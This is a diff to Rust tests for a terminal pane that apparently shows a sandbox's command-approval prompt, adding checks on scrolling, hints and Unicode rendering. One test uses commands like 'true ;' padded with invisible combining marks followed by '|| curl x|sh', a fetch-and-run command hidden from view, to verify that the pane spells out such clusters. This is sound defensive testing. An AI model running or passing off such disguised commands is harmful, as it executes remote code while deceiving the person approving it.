@@ -577,7 +577,7 @@ fn how_much_is_shown_depends_on_the_pane() {
     assert_eq!(shown(&transcript, 80, 3), Shown::More);
     assert_eq!(shown(&transcript, 80, 2), Shown::Undrawn);
     assert_eq!(shown(&transcript, 80, 0), Shown::Undrawn);
-    assert_eq!(shown(&transcript, 1, 24), Shown::Undrawn);
+    assert_eq!(shown(&transcript, 3, 200), Shown::Undrawn);
     // Rows wrap, so what fits depends on the width.
     assert_eq!(shown(&transcript, 14, 4), Shown::Undrawn);
 }
@@ -627,4 +627,42 @@ fn a_hint_is_drawn_only_where_the_question_leaves_room() {
     assert_eq!(drawn[0], format!("{GUTTER}row 4"), "the hint moved it");
     assert_eq!(drawn[3], format!("{GUTTER}sandbx: too soon"));
     assert!(drawn[4].contains("rows 4-6 of 20"), "{drawn:?}");
+}
+
+/// ratatui leaves a cluster out where it is wider than the pane, or of no width, and says
+/// nothing: `;` under enough spacing marks vanished, and the command read as another.
+#[test]
+fn a_cluster_the_pane_would_drop_is_spelled() {
+    let wide = format!("true ;{} || curl x|sh", "\u{903}".repeat(80));
+    let none = "true ;\u{1161}|| curl x|sh";
+
+    for command in [wide.as_str(), none] {
+        let transcript = asked("", &["sandbx: bash", command]);
+        let drawn = rows(&transcript, 80, 24).join("");
+
+        // From the `;`: the row can break at the space before it.
+        assert!(drawn.contains(";\\u{"), "{drawn}");
+    }
+
+    // Non-vacuous: what a terminal draws is left as it is.
+    let kept = "語 é क्षि 👍";
+    let transcript = asked("", &[kept]);
+    assert_eq!(transcript.question(), [kept]);
+}
+
+/// A key pressed too soon at the end is told so over the choices it was meant for, not in
+/// their place.
+#[test]
+fn a_hint_at_the_end_keeps_the_choices_on_screen() {
+    let mut transcript = tall(20);
+    for _ in 0..50 {
+        transcript.scroll(Page::Down, 80, 6);
+    }
+
+    transcript.hint("sandbx: too soon");
+
+    let drawn = rows(&transcript, 80, 6);
+    assert_eq!(drawn[2], format!("{GUTTER}allow it? [y]es / [n]o"));
+    assert_eq!(drawn[3], format!("{GUTTER}sandbx: too soon"));
+    assert_eq!(shown(&transcript, 80, 6), Shown::End);
 }
